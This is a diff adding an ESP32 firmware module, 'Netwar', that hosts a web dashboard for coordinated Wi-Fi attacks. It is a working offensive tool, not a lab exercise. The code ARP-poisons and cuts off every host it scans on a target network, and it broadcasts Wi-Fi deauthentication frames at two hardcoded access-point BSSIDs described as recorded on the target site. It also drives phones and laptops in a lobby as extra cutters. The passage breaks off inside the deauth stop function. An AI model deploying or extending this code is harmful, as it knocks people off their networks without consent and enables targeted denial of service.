@@ -1,0 +1,1117 @@
+/**
+ * @file netwar.cpp
+ * @brief Netwar dashboard host for the T-Embed (AP + web page + lobby relay).
+ *
+ * Same page as the laptop dashboard, served from the ESP so the laptop keeps
+ * its Wi-Fi for the attack. The ESP joins the lobby as a sensor and lists every
+ * device the phones report, exactly like the phone live view. When no other
+ * Netwar device is present it cuts the scanned hosts itself through NetCut;
+ * when a lobby exists, its Start/Stop buttons control the other cutters.
+ */
+
+#include "netwar.h"
+
+#include <ArduinoJson.h>
+#include <DNSServer.h>
+#include <new>
+#include <WiFi.h>
+#include <WiFiUdp.h>
+
+#include "core/display.h"
+#include "core/mykeyboard.h"
+#include "core/wifi/wifi_common.h"
+#include "modules/wifi/deauther.h"
+#include "modules/wifi/netcut.h"
+#include <Preferences.h>
+#include <esp_system.h>
+#include <globals.h>
+
+#define NETWAR_SSID "Grandmas-biscuits"
+#define NETWAR_MAGIC "netcutd2"
+#define NETWAR_PORT 5599
+#define NETWAR_MAX_DEV 20
+#define NETWAR_DEV_TTL 12000UL
+
+// The softAP (its lwIP netif and DHCP server) costs ~23 KB of internal DRAM
+// on this board, the page server ~3 KB and the dashboard task 4 KB. On a busy
+// network the station link alone holds ~50 KB of driver buffers, so after
+// wifiConnecttoKnownNet() only ~29 KB is left: raising the AP on top of that
+// left 3.6 KB, xTaskCreate(4096) failed and every launch from the menu showed
+// "Dashboard failed: task failed". The AP is therefore only raised when the
+// pool can also hold the server and enough headroom to serve the page; the
+// page is served on the station address otherwise, which a phone on the same
+// Wi-Fi reaches just the same.
+// The page lives in flash and is streamed in 512-byte chunks, so the AP no
+// longer has to fit a DRAM copy of it: the server, the dashboard task and the
+// DMA headroom together need under 20 KB. At the old 38 KB guard the AP was
+// always skipped on a busy network (23,268 B free) and the page landed on a
+// station address that client isolation cannot reach.
+// The station link alone leaves ~23 KB of internal DRAM on this board and the
+// softAP takes that down to ~14 KB with a 7 KB largest block, after which the
+// page's TCP socket and the lobby datagram both fail. The AP is therefore only
+// raised when there is no station link (AP-only mode); with a link the page is
+// served on the station address and the lobby keeps its DMA headroom.
+// The board's own NetCut fallback needs this much internal DRAM. Measured on
+// this board: ~23 KB free when the AP is skipped and the cut runs; ~8.8 KB with
+// the AP up and ~6 KB once a page client joins it - at those levels NetCut's
+// burst path panics and resets the board (min-ever internal free seen: 28 B),
+// which also takes the page down. Below this floor the cut is refused and the
+// page keeps being served; a phone or the laptop does the cutting instead.
+#define NETWAR_CUT_MIN_FREE 14000
+// Same wall for the 2.4 GHz stage: it needs a 3 KB task stack plus room for the
+// frame builder and printf. Measured: with a page client on the AP the pool is
+// down to ~3.3 KB, and starting the stage there reset the board. Below this
+// floor the stage is refused and the page keeps being served.
+#define NETWAR_DEAUTH_MIN_FREE 9000
+
+// The AP passphrase is per device and never compiled in: generated from the
+// hardware RNG on first use and kept in NVS, so a published image cannot carry
+// a working key. `netwar ap-pass <8-63 chars>` replaces it; `netwar status`
+// and the Netwar screen show it so a phone can be joined.
+static String s_apPass;
+
+static String nwApPass() {
+    if (s_apPass.length()) return s_apPass;
+    Preferences prefs;
+    bool ready = prefs.begin("netwar", false);
+    if (ready) s_apPass = prefs.getString("appass", "");
+    if (s_apPass.length() < 8 || s_apPass.length() > 63) {
+        static const char chars[] = "abcdefghjkmnpqrstuvwxyzABCDEFGHJKLMNPQRSTUVWXYZ23456789";
+        s_apPass = "";
+        for (int i = 0; i < 14; i++) s_apPass += chars[esp_random() % (sizeof(chars) - 1)];
+        if (ready) prefs.putString("appass", s_apPass);
+        Serial.printf("[NETWAR] AP passphrase generated: %s\n", s_apPass.c_str());
+    }
+    if (ready) prefs.end();
+    return s_apPass;
+}
+
+static bool nwSetApPass(const String &pass) {
+    if (pass.length() < 8 || pass.length() > 63) return false;
+    Preferences prefs;
+    if (!prefs.begin("netwar", false)) return false;
+    prefs.putString("appass", pass);
+    prefs.end();
+    s_apPass = pass;
+    return true;
+}
+
+struct NwDevice {
+    String ip;
+    String role;
+    String state;
+    int targets;
+    bool cutter;   // a peer that can cut (cap != "scan"); sensors cannot
+    unsigned long seen;
+};
+
+static WiFiServer *s_http = nullptr;
+static DNSServer *s_dns = nullptr;
+static WiFiUDP s_udp;
+static TaskHandle_t s_task = nullptr;
+static volatile bool s_running = false;
+static volatile bool s_attack = false;
+static volatile unsigned long s_cmdAt = 0;
+static volatile unsigned long s_stopAt = 0;
+static String s_id;
+static bool s_staUp = false;
+static bool s_ap = false;        // the softAP/"Grandmas-biscuits" is up
+
+// Target picked from the launch scan. The menu never adopts the first saved
+// network any more; the user chooses, and only then is the station connected.
+static String s_pickSsid;
+static String s_pickPass;
+static uint8_t s_pickCh = 0;
+static uint8_t s_pickBssid[6] = {0};
+static bool s_pickValid = false;
+static int s_pickRow = -3;
+
+// Launch picker: the networks in range, strongest first, one row per SSID.
+static bool nwPickTarget() {
+    while (true) {
+        displayTextLine("Scanning Wi-Fi...");
+        if (!wifiEnsureRadioMem()) {
+            displayError("Low RAM for the Wi-Fi scan", true);
+            return false;
+        }
+        WiFi.mode(WIFI_STA);
+        WiFi.disconnect(true, true);
+        vTaskDelay(pdMS_TO_TICKS(120));
+        int n = wifiScanNets(false);
+        if (n <= 0) {
+            displayError("No Wi-Fi networks found", true);
+            return false;
+        }
+        std::vector<Option> opts;
+        std::vector<String> seen;   // one row per SSID
+        std::vector<String> labels; // keeps every row's text alive for Option
+        opts.reserve(n + 2);
+        seen.reserve(n);
+        labels.reserve(n + 2);
+        for (int i = 0; i < n; i++) {
+            String ssid = WiFi.SSID(i);
+            if (!ssid.length()) ssid = "<hidden>";
+            bool dup = false;
+            for (auto &s : seen)
+                if (s == ssid) { dup = true; break; }
+            if (dup) continue;
+            seen.push_back(ssid);
+            labels.push_back(ssid + "  " + String((int)WiFi.RSSI(i)) + "dBm");
+            int si = i;
+            Option opt(labels.back().c_str(), [si]() {
+                s_pickRow = si;
+                returnToMenu = true;
+            });
+            opts.push_back(opt);
+        }
+        opts.push_back({"Rescan", []() { s_pickRow = -2; returnToMenu = true; }});
+        opts.push_back({"Back", []() { s_pickRow = -1; returnToMenu = true; }});
+        s_pickRow = -3;
+        loopOptions(opts, MENU_TYPE_SUBMENU, "Target Wi-Fi");
+        int row = s_pickRow;
+        if (row < 0) {
+            WiFi.scanDelete();
+            if (row == -2) continue;
+            return false;
+        }
+        s_pickSsid = WiFi.SSID(row);
+        uint8_t enc = (uint8_t)WiFi.encryptionType(row);
+        s_pickCh = (uint8_t)WiFi.channel(row);
+        const uint8_t *bssid = WiFi.BSSID(row);
+        if (bssid) memcpy(s_pickBssid, bssid, sizeof(s_pickBssid));
+        String pwd = bruceConfig.getWifiPassword(s_pickSsid);
+        WiFi.scanDelete();
+        if (pwd.length() == 0 && enc != WIFI_AUTH_OPEN) {
+            pwd = keyboard("", 64, "Password: " + s_pickSsid, true);
+            if (pwd == "\x1B") return false;
+        }
+        s_pickPass = pwd;
+        s_pickValid = true;
+        return true;
+    }
+}
+static NwDevice s_devs[NETWAR_MAX_DEV];
+static int s_ndev = 0;
+static String s_lastMsg = "ready";
+static String s_targetSsid;   // the network the cutters are attacking
+static int s_hostCount = 0;        // hosts found by the last scan
+static bool s_standalone = false;  // this board is cutting, no lobby peers
+static volatile int s_pending = 0; // 1 = standalone start, 2 = stop
+static unsigned long s_lastPoison = 0;
+
+// 2.4 GHz stage. The two BSSIDs were recorded on the target site (ch7 and
+// ch9); reason 7 is the usual "class 3 frame from nonassociated station".
+#define NETWAR_DEAUTH_REASON 7
+#define NETWAR_DEAUTH_PPS 12
+static const uint8_t NW_DEAUTH_BSSID_7[6] = {0xfa, 0x92, 0xbf, 0x6d, 0xb8, 0x40};
+static const uint8_t NW_DEAUTH_BSSID_9[6] = {0xfa, 0x92, 0xbf, 0x6d, 0xb5, 0xe2};
+static TaskHandle_t s_dtask = nullptr;
+static volatile bool s_deauth = false;
+static volatile unsigned long s_dSent[2] = {0, 0};
+static volatile unsigned long s_dFail[2] = {0, 0};
+static volatile unsigned long s_dHeld = 0;  // burst held back: radio is on another channel
+// The softAP's own MAC, parsed once when the AP comes up (see
+// nwDeauthOwnBssid: doing this per frame overflowed the deauth task's stack).
+static uint8_t s_apMac[6];
+static bool s_apMacOk = false;
+// The radio state is published by the dashboard task (4 KB stack) so the 3 KB
+// deauth task never has to call into the Wi-Fi stack for it.
+static volatile int s_radioCh = -1;
+static volatile bool s_radioOk = false;
+
+static const char NETWAR_PAGE[] PROGMEM = R"rawliteral(
+<!doctype html><meta charset=utf-8><meta name=viewport content=width=device-width,initial-scale=1><title>NETWAR</title><style>body{background:#0b0d10;color:#e8eaed;font:16px sans-serif;text-align:center;padding:24px}button{padding:14px 26px;border:0;border-radius:10px;font-weight:700;margin:6px}#g{background:#4ade80}#p{background:#24303a;color:#a7b4c1}#d,#m{color:#9aa6b2;font-size:13px;margin-top:12px}#s{font-weight:700;color:#8b95a1}</style><h1>NETWAR</h1><div id=s>DISABLED</div><div id=d>-</div><button id=g onclick=a(1)>Start</button><button id=p onclick=a(0)>Stop</button><div id=m></div><script>const g=id=>document.getElementById(id);async function r(){try{let d=await(await fetch("/api/status")).json(),t=d.targets||{};g("s").textContent=d.active?"ACTIVE":"DISABLED";g("s").style.color=d.active?"#4ade80":"";g("g").disabled=d.active;g("p").disabled=!d.active;g("d").textContent=(d.ssid||"-")+" | "+(t.all||0)+" all "+(t.mine||0)+" mine";g("m").textContent=d.detail||""}catch(e){g("m").textContent="offline"}}async function a(s){try{let d=await(await fetch("/api/"+(s?"start":"stop"),{method:"POST"})).json();g("m").textContent=d.message||""}catch(e){g("m").textContent="failed"}setTimeout(r,600)}r()</script>
+)rawliteral";
+
+// ---------------------------------------------------------------------------
+// helpers
+// ---------------------------------------------------------------------------
+
+static String nwMac() {
+    // Cache it. WiFi.macAddress() formats with snprintf -> _svfprintf_r, which
+    // needs about 2 KB of stack, and nwSendHeartbeat() called this every 2 s
+    // from the 3 KB dashboard task. Decoded panic: nwLoopTask -> nwSendHeartbeat
+    // -> nwMac -> WiFi.macAddress() -> snprintf -> _svfprintf_r. The first call
+    // happens on the console task when the dashboard starts, so the cache is
+    // warm before the loop runs.
+    static String cached;
+    if (cached.length()) return cached;
+    cached = WiFi.macAddress();
+    if (cached.length() == 0) cached = "02:00:00:00:00:01";
+    return cached;
+}
+
+// With the AP up the internal pool falls to ~8.7 KB and the largest DMA block
+// to ~7 KB, so a lobby datagram cannot be allocated: endPacket() fails with
+// ENOMEM (12) and the core prints that error every 2 s. Skip the send instead
+// and say it once - in that configuration the page is the reachable half.
+static bool s_udpPaused = false;
+
+static bool nwUdpRoom() {
+    if (heap_caps_get_largest_free_block(MALLOC_CAP_INTERNAL | MALLOC_CAP_DMA) >= 1600) {
+        s_udpPaused = false;
+        return true;
+    }
+    if (!s_udpPaused) {
+        s_udpPaused = true;
+        Serial.println("[NETWAR] lobby paused: no internal DMA block for a datagram while the AP is up");
+    }
+    return false;
+}
+
+static void nwBroadcast() {
+    if (!nwUdpRoom()) return;
+    IPAddress ip = WiFi.localIP();
+    IPAddress mask = WiFi.subnetMask();
+    IPAddress bc;
+    for (int i = 0; i < 4; i++) bc[i] = ip[i] | (~mask[i] & 0xFF);
+    s_udp.beginPacket(bc, NETWAR_PORT);
+    s_udp.write((const uint8_t *)"", 0);
+    s_udp.endPacket();
+}
+
+static void nwSendJson(JsonDocument &doc, const IPAddress &to) {
+    if (!nwUdpRoom()) return;
+    String out;
+    serializeJson(doc, out);
+    s_udp.beginPacket(to, NETWAR_PORT);
+    s_udp.write((const uint8_t *)out.c_str(), out.length());
+    s_udp.endPacket();
+}
+
+static void nwSendHeartbeat(const IPAddress &to) {
+    if (!s_staUp) return;
+    JsonDocument d;
+    d["magic"] = NETWAR_MAGIC;
+    d["id"] = s_id;
+    d["ip"] = WiFi.localIP().toString();
+    d["mac"] = nwMac();
+    d["state"] = s_attack ? "attack" : "ready";
+    d["n"] = s_standalone ? s_hostCount : 0;
+    d["cap"] = "scan";
+    d["kind"] = "esp32";
+    d["name"] = "esp32";
+    d["ver"] = "esp";
+    nwSendJson(d, to);
+}
+
+static bool nwSendCmd(const char *cmd) {
+    bool start = strcmp(cmd, "start") == 0;
+    if (!s_staUp) {
+        s_lastMsg = "no target Wi-Fi";
+        return false;
+    }
+    // The board is a lobby member too: START/STOP always runs locally, then
+    // the same packet goes out so every phone/laptop shard follows together.
+    s_pending = start ? 1 : 2;
+    s_attack = start;
+    s_cmdAt = millis();
+    s_stopAt = start ? 0UL : millis();
+    s_lastMsg = start ? "start queued" : "stop queued";
+    if (s_ndev == 0) return true;
+
+    JsonDocument d;
+    d["magic"] = NETWAR_MAGIC;
+    d["q"] = "cmd";
+    d["cmd"] = cmd;
+    d["id"] = s_id;
+    d["ip"] = s_staUp ? WiFi.localIP().toString() : WiFi.softAPIP().toString();
+    d["ts"] = (uint32_t)(millis() / 1000);
+    IPAddress ip = WiFi.localIP();
+    IPAddress mask = WiFi.subnetMask();
+    IPAddress bc;
+    for (int i = 0; i < 4; i++) bc[i] = ip[i] | (~mask[i] & 0xFF);
+    for (int i = 0; i < 3; i++) {
+        if (s_staUp) {
+            nwSendJson(d, bc);
+            nwSendJson(d, IPAddress(255, 255, 255, 255));
+        }
+        vTaskDelay(pdMS_TO_TICKS(80));
+    }
+    s_attack = start;
+    s_cmdAt = millis();
+    s_stopAt = start ? 0UL : millis();
+    // No station link means no lobby to command: say so instead of claiming
+    // the packet went out when nothing was transmitted.
+    bool sent = s_staUp;
+    s_lastMsg = !sent ? "no target Wi-Fi - not sent"
+                      : (start ? "start sent to the lobby"
+                               : "stop sent to the lobby");
+    return sent;
+}
+
+static NwDevice *nwFind(const String &ip, bool create) {
+    for (int i = 0; i < s_ndev; i++)
+        if (s_devs[i].ip == ip) return &s_devs[i];
+    if (!create || s_ndev >= NETWAR_MAX_DEV) return nullptr;
+    NwDevice *d = &s_devs[s_ndev++];
+    d->ip = ip;
+    d->role = "?";
+    d->state = "?";
+    d->targets = 0;
+    d->cutter = false;
+    d->seen = millis();
+    return d;
+}
+
+static void nwPrune() {
+    unsigned long now = millis();
+    int w = 0;
+    for (int i = 0; i < s_ndev; i++) {
+        if (now - s_devs[i].seen > NETWAR_DEV_TTL) continue;
+        if (w != i) s_devs[w] = s_devs[i];
+        w++;
+    }
+    s_ndev = w;
+}
+
+// "all" covers the peer shard counts, "mine" only the standalone cut.
+static void nwCounts(int &all, int &mine, int &other) {
+    int peers = 0;
+    for (int i = 0; i < s_ndev; i++) peers += s_devs[i].targets;
+    all = peers > s_hostCount ? peers : s_hostCount;
+    mine = s_standalone ? s_hostCount : 0;
+    other = all > mine ? all - mine : 0;
+}
+
+static void nwStandaloneStop() {
+    if (s_standalone) netcutResumeAll();
+    s_standalone = false;
+    s_attack = false;
+    s_pending = 0;
+    s_lastMsg = "stopped";
+}
+
+static void nwStandaloneStart() {
+    if (!s_staUp) {
+        s_attack = false;
+        s_lastMsg = "no target Wi-Fi";
+        return;
+    }
+    if (s_standalone && s_attack) return;
+    // A lobby with a real cutter owns the cut. The board is a scan-only sensor
+    // (cap=scan) and used to cut the same hosts as the phone in parallel, which
+    // doubles the forged frames and the restore work. Only fall back to the
+    // board's own cut when every peer is a sensor.
+    bool lobbyCutter = false;
+    for (int i = 0; i < s_ndev; i++)
+        if (s_devs[i].cutter) { lobbyCutter = true; break; }
+    if (lobbyCutter) {
+        s_standalone = false;
+        s_attack = true;
+        s_lastMsg = "start sent to the lobby";
+        return;
+    }
+    // Serving the page and cutting on the same radio do not both fit: refuse
+    // the cut rather than reset the board and lose the dashboard with it.
+    unsigned freeInt = (unsigned)heap_caps_get_free_size(MALLOC_CAP_INTERNAL);
+    if (freeInt < NETWAR_CUT_MIN_FREE) {
+        s_attack = false;
+        s_pending = 0;
+        s_standalone = false;
+        s_lastMsg = "board cut needs " + String((unsigned)NETWAR_CUT_MIN_FREE) + " B free, " +
+                    String(freeInt) + " left with the AP - cut from a phone or the laptop";
+        Serial.printf("[NETWAR] cut refused: internal free %u < %u (page kept)\n", freeInt,
+                      (unsigned)NETWAR_CUT_MIN_FREE);
+        return;
+    }
+    if (netcutDeviceCount() <= 0) s_hostCount = netcutScanDevices();
+    else s_hostCount = netcutDeviceCount();
+    if (s_hostCount <= 0) {
+        s_attack = false;
+        s_lastMsg = "no hosts found";
+        return;
+    }
+    // A lobby peer is a Netwar device, not a target: skip its IP so the board
+    // never cuts the phones it is coordinating with.
+    String peerIps[NETWAR_MAX_DEV];
+    int peerCount = 0;
+    for (int i = 0; i < s_ndev && peerCount < NETWAR_MAX_DEV; i++) peerIps[peerCount++] = s_devs[i].ip;
+    netcutCutAllExcept(peerIps, peerCount);
+    s_standalone = true;
+    s_attack = true;
+    s_cmdAt = millis();
+    s_stopAt = 0;
+    s_lastPoison = millis();
+    s_lastMsg = "standalone cut " + String(s_hostCount) + " host(s)";
+}
+
+// ---------------------------------------------------------------------------
+// lobby state
+// ---------------------------------------------------------------------------
+
+static void nwTick() {
+    if (s_dns) s_dns->processNextRequest();
+
+    int size = s_udp.parsePacket();
+    if (size > 0) {
+        char buf[1024];
+        int n = s_udp.read(buf, sizeof(buf) - 1);
+        if (n > 0) {
+            buf[n] = 0;
+            JsonDocument doc;
+            if (!deserializeJson(doc, buf) && doc["magic"] == NETWAR_MAGIC) {
+                IPAddress from = s_udp.remoteIP();
+                if (doc["q"] == "who") {
+                    nwSendHeartbeat(from);
+                } else if (doc["q"] == "cmd") {
+                    // A phone/laptop Start/Stop must also drive this board.
+                    String id = doc["id"] | "";
+                    String cmd = doc["cmd"] | "";
+                    if (id != s_id && (cmd == "start" || cmd == "stop")) {
+                        s_pending = cmd == "start" ? 1 : 2;
+                        s_cmdAt = millis();
+                        if (cmd == "stop") s_stopAt = millis();
+                    }
+                } else {
+                    String ip = doc["ip"] | from.toString().c_str();
+                    if (ip != WiFi.localIP().toString()) {
+                        String kind = doc["kind"] | "";
+                        String cap = doc["cap"] | "cut";
+                        const char *role = kind.length() ? kind.c_str() : (strcmp(cap.c_str(), "scan") == 0 ? "phone" : "su-phone");
+                        NwDevice *d = nwFind(ip, true);
+                        if (d) {
+                            d->role = role;
+                            d->cutter = strcmp(cap.c_str(), "scan") != 0 &&
+                                        strcmp(kind.c_str(), "esp32") != 0;
+                            d->state = String((const char *)(doc["state"] | "?"));
+                            d->state.toUpperCase();
+                            d->targets = doc["n"] | 0;
+                            d->seen = millis();
+                            // a cutter knows which network it is cutting
+                            String ssid = doc["ssid"] | "";
+                            if (ssid.length() && strcmp(cap.c_str(), "scan") != 0)
+                                s_targetSsid = ssid;
+                        }
+                    }
+                }
+            }
+        }
+    }
+
+    nwPrune();
+    bool active = s_standalone ? s_attack : false;
+    unsigned long now = millis();
+    if (!s_standalone) {
+        for (int i = 0; i < s_ndev; i++) {
+            // a heartbeat that arrived before the STOP was pressed cannot make
+            // the page look active again
+            if (s_stopAt && (long)(s_devs[i].seen - s_stopAt) <= 0) continue;
+            if (s_devs[i].state == "ATTACK") active = true;
+        }
+        // keep the button state for a moment after the command, before the
+        // first heartbeats come back in ATTACK
+        if (now - s_cmdAt < 4000) active = s_attack;
+        // A phone that is still reporting ATTACK for a moment must not undo a
+        // STOP the user just pressed: hold DISABLED until the command has had
+        // time to reach every device.
+        else if (s_stopAt && now - s_stopAt < 15000) active = false;
+    }
+    s_attack = active;
+}
+
+static String nwStatusJson();
+static void nwHttpPoll();
+
+static void nwLoopTask(void *param) {
+    (void)param;
+    unsigned long lastBeat = 0;
+    while (s_running) {
+        if (s_pending == 1) {
+            s_pending = 0;
+            nwStandaloneStart();
+        } else if (s_pending == 2) {
+            s_pending = 0;
+            nwStandaloneStop();
+        }
+        nwTick();
+        nwHttpPoll();
+        if (s_standalone && s_attack && millis() - s_lastPoison >= 300) {
+            s_lastPoison = millis();
+            String peerIps[NETWAR_MAX_DEV];
+            int peerCount = 0;
+            for (int i = 0; i < s_ndev && peerCount < NETWAR_MAX_DEV; i++)
+                peerIps[peerCount++] = s_devs[i].ip;
+            netcutPoisonAllExcept(peerIps, peerCount, 1);
+        }
+        // Keep the deauth task's view of the radio current without making it
+        // call the Wi-Fi stack: WiFi.channel() from a 3 KB task is what reset
+        // the board on the first deauth run with the AP up.
+        s_radioCh = WiFi.channel();
+        s_radioOk = s_staUp ? (WiFi.status() == WL_CONNECTED) : s_ap;
+        if (s_staUp && millis() - lastBeat > 2000) {
+            lastBeat = millis();
+            nwSendHeartbeat(IPAddress(255, 255, 255, 255));
+            IPAddress ip = WiFi.localIP();
+            IPAddress mask = WiFi.subnetMask();
+            IPAddress bc;
+            for (int i = 0; i < 4; i++) bc[i] = ip[i] | (~mask[i] & 0xFF);
+            nwSendHeartbeat(bc);
+        }
+        vTaskDelay(pdMS_TO_TICKS(50));
+    }
+    s_task = nullptr;
+    vTaskDelete(nullptr);
+}
+
+static String nwStatusJson() {
+    JsonDocument doc;
+    bool active = s_attack;
+    doc["active"] = active;
+    doc["state"] = active ? "ATTACK" : "READY";
+    // TARGET WI-FI is the network under attack, never this board's own AP.
+    String target = s_targetSsid;
+    if (!target.length() && s_staUp) target = WiFi.SSID();
+    doc["ssid"] = target.length() ? target : String("-");
+    doc["shard"][0] = 0;
+    doc["shard"][1] = 1 + s_ndev;
+    int all, mine, other;
+    nwCounts(all, mine, other);
+    doc["targets"]["all"] = all;
+    doc["targets"]["mine"] = mine;
+    doc["targets"]["other"] = other;
+    // Deliberately no per-device array: the page needs only the counts and the
+    // detail line, and keeping this JSON under one TCP segment is what lets it
+    // be served with ~13 KB of internal DRAM free (a larger body wedges lwIP).
+    doc["lobby"] = 1 + s_ndev;
+    doc["detail"] = String(1 + s_ndev) + " device(s) in the lobby   " + s_lastMsg;
+    String out;
+    serializeJson(doc, out);
+    return out;
+}
+
+// ---------------------------------------------------------------------------
+// tiny synchronous HTTP server
+// ---------------------------------------------------------------------------
+// ESPAsyncWebServer keeps an AsyncTCP task and hands whole responses to lwIP.
+// With the station link up this board has ~14 KB of internal DRAM, and four
+// parked 1.5 KB segments are enough to wedge every following response: the
+// page loaded once after 9 s and the next request timed out. This server runs
+// in the dashboard task, writes one bounded chunk at a time with a yield
+// between chunks, and closes the socket itself, so nothing can sit unsent.
+
+static void nwHttpSend(WiFiClient &c, const char *type, const char *body, unsigned len) {
+    c.printf("HTTP/1.1 200 OK\r\nContent-Type: %s\r\nContent-Length: %u\r\n"
+             "Connection: close\r\nCache-Control: no-store\r\n\r\n",
+             type, len);
+    unsigned sent = 0;
+    unsigned long start = millis();
+    while (sent < len && c.connected() && millis() - start < 5000) {
+        unsigned n = len - sent;
+        if (n > 512) n = 512;
+        size_t w = c.write((const uint8_t *)(body + sent), n);
+        if (w == 0) {
+            vTaskDelay(pdMS_TO_TICKS(5));
+            continue;
+        }
+        sent += (unsigned)w;
+        vTaskDelay(1); // let the radio drain before the next chunk
+    }
+    c.flush();
+}
+
+static void nwHttpPoll() {
+    if (!s_http) return;
+    WiFiClient c = s_http->available();
+    if (!c) return;
+    c.setTimeout(2);
+    String req = c.readStringUntil('\n');
+    req.trim();
+    int contentLen = 0;
+    for (int i = 0; i < 24; i++) {
+        String h = c.readStringUntil('\n');
+        if (!h.length() || h == "\r") break;
+        if (h.startsWith("Content-Length:")) contentLen = h.substring(15).toInt();
+    }
+    for (int i = 0; i < contentLen && c.connected(); i++) c.read();
+    int a = req.indexOf(' ');
+    int b = a < 0 ? -1 : req.indexOf(' ', a + 1);
+    String path = (a > 0 && b > a) ? req.substring(a + 1, b) : String("/");
+    int q = path.indexOf('?');
+    if (q >= 0) path = path.substring(0, q);
+    bool get = req.startsWith("GET ");
+    bool post = req.startsWith("POST ");
+    if (get && path == "/api/status") {
+        String js = nwStatusJson();
+        nwHttpSend(c, "application/json", js.c_str(), js.length());
+    } else if (post && (path == "/api/start" || path == "/api/stop")) {
+        bool start = path.endsWith("start");
+        bool ok = nwSendCmd(start ? "start" : "stop");
+        const char *js;
+        if (!ok) js = "{\"ok\":false,\"message\":\"no target Wi-Fi - not sent\"}";
+        else if (start) js = "{\"ok\":true,\"message\":\"start sent to the lobby\"}";
+        else js = "{\"ok\":true,\"message\":\"stop sent to the lobby\"}";
+        nwHttpSend(c, "application/json", js, strlen(js));
+    } else {
+        nwHttpSend(c, "text/html", NETWAR_PAGE, strlen_P(NETWAR_PAGE));
+    }
+    c.stop();
+}
+
+// ---------------------------------------------------------------------------
+// 2.4 GHz stage (broadcast deauth on the recorded BSSIDs)
+// ---------------------------------------------------------------------------
+
+// The board's own AP MAC is never a target. It is parsed once when the AP is
+// raised, never from this task: WiFi.softAPmacAddress() formats with snprintf,
+// which needs about 2 KB of stack, and calling it from the 3 KB deauth task
+// reset the board as soon as the AP was actually up (it was always skipped
+// before row 292, so this path had never run).
+static bool nwDeauthOwnBssid(const uint8_t *bssid) {
+    if (!s_ap || !s_apMacOk) return false;
+    return memcmp(bssid, s_apMac, 6) == 0;
+}
+
+// True only when the radio is already on that channel. Nothing in the deauth
+// stage is allowed to retune: deauthBroadcastBurst() calls
+// esp_wifi_set_channel(), and a channel change drops the station association -
+// which is exactly what used to erase the dashboard mid-attack. The softAP is
+// raised on the station's channel, so a burst on this channel leaves both the
+// AP clients' page and the LAN address intact.
+static bool nwDeauthOnChannel(int ch) { return s_radioOk && s_radioCh == ch; }
+
+static void nwDeauthTask(void *param) {
+    unsigned long lastLog = 0;
+    while (s_deauth) {
+        for (int i = 0; i < NETWAR_DEAUTH_PPS && s_deauth; i++) {
+            bool ch7 = !nwDeauthOwnBssid(NW_DEAUTH_BSSID_7) &&
+                       nwDeauthOnChannel(7);
+            bool ch9 = !nwDeauthOwnBssid(NW_DEAUTH_BSSID_9) &&
+                       nwDeauthOnChannel(9);
+            if (!ch7 && !ch9) s_dHeld++;
+            if (ch7) {
+                if (deauthBroadcastBurst(NW_DEAUTH_BSSID_7, 7, NETWAR_DEAUTH_REASON, 1))
+                    s_dSent[0]++;
+                else
+                    s_dFail[0]++;
+            }
+            if (ch9) {
+                if (deauthBroadcastBurst(NW_DEAUTH_BSSID_9, 9, NETWAR_DEAUTH_REASON, 1))
+                    s_dSent[1]++;
+                else
+                    s_dFail[1]++;
+            }
+            vTaskDelay(pdMS_TO_TICKS(1000 / NETWAR_DEAUTH_PPS));
+        }
+        if (millis() - lastLog > 5000) {
+            lastLog = millis();
+            Serial.printf("[NETWAR] deauth reason=%d ch7 fa:92:bf:6d:b8:40 sent=%lu fail=%lu "
+                          "ch9 fa:92:bf:6d:b5:e2 sent=%lu fail=%lu held=%lu radio-ch=%d\n",
+                          NETWAR_DEAUTH_REASON, s_dSent[0], s_dFail[0], s_dSent[1], s_dFail[1],
+                          s_dHeld, (int)s_radioCh);
+        }
+    }
+    s_dtask = nullptr;
+    vTaskDelete(nullptr);
+}
+
+bool netwarDeauthStart() {
+    if (s_deauth) return true;
+    // The board is APSTA while the dashboard is up: the softAP keeps serving
+    // the page and this stage injects frames on the station side. If the radio
+    // pool cannot hold both, the dashboard is stopped and STA-only is retried.
+    bool hadDash = netwarDashboardRunning();
+    // One radio, one job. With the dashboard up the AP, its DHCP/DNS and the
+    // page leave ~8.8 KB internal DRAM (~4 KB once a page client joins), while
+    // this stage needs a 3 KB task plus the frame builder - measured: every run
+    // with the dashboard up either refused on the radio-memory check or reset
+    // the board mid-burst, and a reset takes the page down with it. The stage
+    // is therefore refused while the dashboard runs; `netwar off` first and the
+    // dashboard is not endangered.
+    if (hadDash) {
+        Serial.println("[NETWAR] deauth needs the dashboard off (one radio, ~8 KB DRAM) - page kept");
+        return false;
+    }
+    // Without a dashboard there is still a floor: the task stack and its printf
+    // must fit, or the allocation panics.
+    unsigned freeNow = (unsigned)heap_caps_get_free_size(MALLOC_CAP_INTERNAL);
+    if (freeNow < NETWAR_DEAUTH_MIN_FREE) {
+        Serial.printf("[NETWAR] deauth refused: internal free %u < %u\n", freeNow,
+                      (unsigned)NETWAR_DEAUTH_MIN_FREE);
+        return false;
+    }
+    // With the dashboard up the radio is never reset here: WIFI_OFF drops the
+    // softAP and the station link, i.e. the page the user is looking at. A
+    // dashboard that cannot also hold this stage keeps serving instead.
+    if (!wifiEnsureRadioMem()) {
+        if (hadDash) {
+            Serial.println("[NETWAR] deauth ERR no radio memory - dashboard kept");
+            return false;
+        }
+        WiFi.disconnect(true);
+        WiFi.mode(WIFI_OFF);
+        vTaskDelay(pdMS_TO_TICKS(200));
+    }
+    if (!wifiEnsureRadioMem()) return false;
+    WiFi.mode(hadDash && s_ap ? WIFI_AP_STA : WIFI_STA);
+    vTaskDelay(pdMS_TO_TICKS(100));
+    // Publish the radio state here, on the caller's stack: the task below polls
+    // this instead of touching the Wi-Fi stack itself.
+    s_radioCh = WiFi.channel();
+    s_radioOk = s_staUp ? (WiFi.status() == WL_CONNECTED) : s_ap;
+    s_dSent[0] = s_dSent[1] = 0;
+    s_dFail[0] = s_dFail[1] = 0;
+    s_deauth = true;
+    if (xTaskCreate(nwDeauthTask, "netwar_deauth", 3072, nullptr, 2, &s_dtask) != pdPASS) {
+        s_deauth = false;
+        if (hadDash) {
+            // Keep the dashboard and retry at a smaller stack: the page is the
+            // user's only link to the board, so it is never stopped for this.
+            Serial.println("[NETWAR] deauth task did not fit with the AP - retry at 2 KB, dashboard kept");
+            s_deauth = true;
+            if (xTaskCreate(nwDeauthTask, "netwar_deauth", 2048, nullptr, 2, &s_dtask) != pdPASS) {
+                s_deauth = false;
+                Serial.println("[NETWAR] deauth did not start - dashboard kept");
+            }
+        }
+        return s_deauth;
+    }
+    return true;
+}
+
+void netwarDeauthStop() {
+    if (!s_deauth) return;
+    s_deauth = false;
